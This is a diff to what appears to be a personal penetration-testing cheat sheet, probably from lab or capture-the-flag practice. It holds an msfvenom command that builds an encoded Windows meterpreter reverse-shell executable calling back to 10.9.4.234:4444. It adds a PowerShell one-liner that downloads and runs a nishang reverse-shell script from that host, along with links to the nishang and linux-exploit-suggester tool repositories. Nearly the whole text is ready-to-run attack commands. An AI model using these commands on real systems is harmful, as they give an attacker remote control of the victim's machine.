@@ -1,5 +1,12 @@
 # msfvenom
-msfvenom -p windows/meterpreter/reverse_tcp -a x86 --encoder x86/shikata_ga_nai LHOST=10.9.4.234 LPORT=4444 -f exe -o bad.exe   
+     msfvenom -p windows/meterpreter/reverse_tcp -a x86 --encoder x86/shikata_ga_nai LHOST=10.9.4.234 LPORT=4444 -f exe -o bad.exe   
+
+# next powershelgl
+     powershell iex (New-Object Net.WebClient).DownloadString('http://10.9.4.234/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress 10.9.4.234 -Port 4444 
+
+## power shell
+https://github.com/samratashok/nishang/
+
 
 # Linux exploit suggester
 [linux-exploit-suggester](https://github.com/mzet-/linux-exploit-suggester)
